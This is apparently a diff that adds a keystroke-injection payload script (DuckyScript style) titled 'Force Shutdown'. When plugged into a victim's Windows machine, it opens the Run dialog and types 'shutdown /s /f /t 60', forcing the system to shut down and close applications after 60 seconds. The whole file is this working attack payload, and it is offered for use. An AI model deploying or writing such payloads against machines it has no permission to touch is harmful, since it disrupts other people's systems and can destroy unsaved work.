@@ -1,0 +1,15 @@
+REM ================================================
+REM Payload: Force Shutdown
+REM ================================================
+REM Forces a system shutdown with a 60 second timer.
+REM Uses: lib/open_run.dd
+REM ================================================
+
+REM --- Open Run Dialog (lib/open_run.dd) ---
+DELAY 500
+GUI r
+DELAY 500
+
+REM --- Execute shutdown command ---
+STRING shutdown /s /f /t 60
+ENTER
